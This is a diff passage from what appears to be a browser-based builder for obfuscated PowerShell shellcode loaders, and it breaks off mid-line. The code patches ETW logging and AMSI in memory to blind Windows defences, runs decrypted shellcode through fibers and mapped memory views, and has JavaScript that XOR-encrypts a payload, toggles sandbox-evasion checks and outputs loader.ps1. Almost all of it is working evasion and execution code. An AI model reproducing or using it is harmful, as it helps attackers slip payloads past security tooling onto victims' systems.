-    $psEtw    = Get-FibStr -codes ${ea('System.Management.Automation.Tracing.PSEtwLogProvider')} -seed ${fibSeed}
-    $etwField = Get-FibStr -codes ${ea('etwProvider')} -seed ${fibSeed}
+    $scName  =Get-FibStr -codes ${ea('System.Core')} -seed ${fibSeed}
+    $evtProv =Get-FibStr -codes ${ea('System.Diagnostics.Eventing.EventProvider')} -seed ${fibSeed}
+    $mEnabled=Get-FibStr -codes ${ea('m_enabled')} -seed ${fibSeed}
+    $psEtw   =Get-FibStr -codes ${ea('System.Management.Automation.Tracing.PSEtwLogProvider')} -seed ${fibSeed}
+    $etwField=Get-FibStr -codes ${ea('etwProvider')} -seed ${fibSeed}
 
     [Reflection.Assembly]::LoadWithPartialName($scName).GetType($evtProv).GetField($mEnabled,$bfNI).SetValue(
         [Ref].Assembly.GetType($psEtw).GetField($etwField,$bfNS).GetValue($null),$zero)
 }
 `:''}
 ${opts.amsi?`# ==============================================================
-# STAGE 4 — AMSI patch
+# STAGE 4 - AMSI patch
 # ==============================================================
 function Invoke-AmsiPatch {
-    $dllN    = Get-FibStr -codes ${ea('amsi.dll')} -seed ${fibSeed}
-    $funcN   = Get-FibStr -codes ${ea('AmsiInitialize')} -seed ${fibSeed}
-    $amsiAddr = Get-ProcAddr $dllN $funcN
-
-    $vpPtr  = Get-ProcByHash "kernel32.dll" ([uint32]${h_VP})
-    $vpType = New-DelegateType ([bool]) @([IntPtr],[UIntPtr],[UInt32],[UInt32].MakeByRefType())
-    $VP     = New-Delegate $vpPtr $vpType
+    $dllN =Get-FibStr -codes ${ea('amsi.dll')} -seed ${fibSeed}
+    $funcN=Get-FibStr -codes ${ea('AmsiInitialize')} -seed ${fibSeed}
+    $amsiAddr=Get-ProcAddr $dllN $funcN
+    $vpPtr =Get-ProcByHash "kernel32.dll" ([uint32]${h_VP})
+    $vpType=New-DelegateType ([bool]) @([IntPtr],[UIntPtr],[UInt32],[UInt32].MakeByRefType())
+    $VP    =New-Delegate $vpPtr $vpType
     $p1=[byte]((Get-ChaosInt -seed 1.414 -iterations 20 -modulo 512) -bxor ((Get-ChaosInt -seed 1.414 -iterations 20 -modulo 512) -bxor 0x31))
     $p2=[byte]((Get-ChaosInt -seed 2.828 -iterations 20 -modulo 512) -bxor ((Get-ChaosInt -seed 2.828 -iterations 20 -modulo 512) -bxor 0xC0))
     $p3=[byte]((Get-ChaosInt -seed 5.656 -iterations 20 -modulo 512) -bxor ((Get-ChaosInt -seed 5.656 -iterations 20 -modulo 512) -bxor 0xC3))
     $patch=[byte[]]@($p1,$p2,$p3)
     $old=[UInt32]0
-    $VP.Invoke($amsiAddr,[UIntPtr]3,0x40,[ref]$old)|Out-Null
-    [System.Runtime.InteropServices.Marshal]::Copy($patch,0,$amsiAddr,3)
-    $VP.Invoke($amsiAddr,[UIntPtr]3,$old,[ref]$old)|Out-Null
-}
-`:''}
-# ==============================================================
-# STAGE 5 — MapViewOfFile dual-view + Fiber execution
-# ==============================================================
-function Invoke-FiberLoader {
-    param([byte[]]$shellcode)
-    $CFM=New-Delegate (Get-ProcByHash "kernel32.dll" ([uint32]${h_CFM})) (New-DelegateType ([IntPtr]) @([IntPtr],[UInt32],[UInt32],[UInt32],[UInt32],[UInt32]))
-    $MVF=New-Delegate (Get-ProcByHash "kernel32.dll" ([uint32]${h_MVF})) (New-DelegateType ([IntPtr]) @([IntPtr],[UInt32],[UInt32],[UInt32],[UInt32]))
-    $CTF=New-Delegate (Get-ProcByHash "kernel32.dll" ([uint32]${h_CTF})) (New-DelegateType ([IntPtr]) @([IntPtr]))
-    $CRF=New-Delegate (Get-ProcByHash "kernel32.dll" ([uint32]${h_CF}))  (New-DelegateType ([IntPtr]) @([UIntPtr],[IntPtr],[IntPtr]))
-    $STF=New-Delegate (Get-ProcByHash "kernel32.dll" ([uint32]${h_STF})) (New-DelegateType ([void])   @([IntPtr]))
-
-    $sz=$shellcode.Length -as [UInt32]
-    $phi=1.6180339887
-    $pf=[UInt32]([int]([math]::Floor($phi*63.9)) -bxor ([int]([math]::Floor($phi*63.9)) -bxor 0x40))
-    $hMap=$CFM.Invoke([IntPtr](-1),0,$pf,0,$sz,0)
-    $rw=$MVF.Invoke($hMap,0x0002,0,0,$sz)
-    [System.Runtime.InteropServices.Marshal]::Copy($shellcode,0,$rw,$shellcode.Length)
-    $rx=$MVF.Invoke($hMap,0x0020,0,0,$sz)
-    $mf=$CTF.Invoke([IntPtr]::Zero)
-    $sf=$CRF.Invoke([UIntPtr]0x10000,$rx,[IntPtr]::Zero)
-    $STF.Invoke($sf)
-}
-
-# ==============================================================
-# ENTRYPOINT
-# ==============================================================
-${sbChecks?`if (-not (Test-Environment)) { exit }`:''}
-${opts.etw?'Invoke-EtwPatch':''}
-${opts.amsi?'Invoke-AmsiPatch':''}
-
-${twoStage
-  ?`$intermediateBlob=[Convert]::FromBase64String("${inter}")
-$encShellcode=[Convert]::FromBase64String("${enc}")
-$realKey=Get-TwoStageKey -intermediateBlob $intermediateBlob -seed ${seed}L`
-  :`$encShellcode=[Convert]::FromBase64String("${enc}")
-$realKey=Get-LorenzKey -seed ${seed}L`}
-
-$shellcode=Invoke-XorDecrypt -blob $encShellcode -key $realKey
-Invoke-FiberLoader -shellcode $shellcode
-`
-}
-
-async function generate(){
-  if (!rawBytes){ log('No file loaded','err'); return }
-  log('Starting...','info'); prog(5)
-
-  const seedStr = document.getElementById('lorenzSeed').value.trim()
-  const seed    = seedStr.startsWith('0x')||seedStr.startsWith('0X') ? parseInt(seedStr,16) : parseInt(seedStr)
-  const fibSeed = parseInt(document.getElementById('fibSeed').value)
-  const stages  = parseInt(document.getElementById('keyStages').value)
-  const psVer   = document.getElementById('psVersion').value
-
-  const opts = {
-    timing: isOn('tog_timing'), uptime: isOn('tog_uptime'),
-    procs:  isOn('tog_procs'),  domain: isOn('tog_domain'),
-    etw:    isOn('tog_etw'),    amsi:   isOn('tog_amsi'),
-  }
-
-  log(`PS${psVer} | Seed: 0x${seed.toString(16).toUpperCase()} | FibSeed: ${fibSeed} | Stages: ${stages}`, 'info')
-  prog(15)
-
-  let encBlob, interBlob=null
-
-  if (stages===1){
-    const realKey = lorenzKey(seed)
-    encBlob = xorBytes(rawBytes, realKey)
-    log('Lorenz key derived','ok')
-  } else {
-    const stage1 = lorenzKey(seed)
-    const realKey = crypto.getRandomValues(new Uint8Array(32))
-    interBlob = xorBytes(realKey, stage1)
-    encBlob   = xorBytes(rawBytes, realKey)
-    log('Stage-1 Lorenz key derived','ok')
-    log('Random real key generated','ok')
-    log('Intermediate blob encrypted','ok')
-  }
-
-  prog(70)
-  log('Shellcode encrypted ('+encBlob.length+' bytes)','ok')
-  prog(90)
-
-  document.getElementById('output').value = buildPS1(encBlob, interBlob, seed, seedStr, fibSeed, opts, psVer)
-  prog(100)
-  log('Done — PS1 ready','ok')
-}
-
-function copyOut(){
-  const v=document.getElementById('output').value
-  if(!v){log('Nothing to copy','warn');return}
-  navigator.clipboard.writeText(v).then(()=>log('Copied to clipboard','ok'))
-}
-function dlOut(){
-  const v=document.getElementById('output').value
-  if(!v){log('Nothing to download','warn');return}
-  const a=document.createElement('a')
-  a.href=URL.createObjectURL(new Blob([v],{type:'text/plain'}))
-  a.download='loader.ps1'
-  document.body.appendChild(a);a.click();document.body.removeChild(a)
-  log('Downloaded loader.ps1','ok')
-}
-</script>
-</body>
-</html>
+    $VP.Invoke($amsiAddr,[UIntPtr]3,[UInt32]0x40,[ref]$old
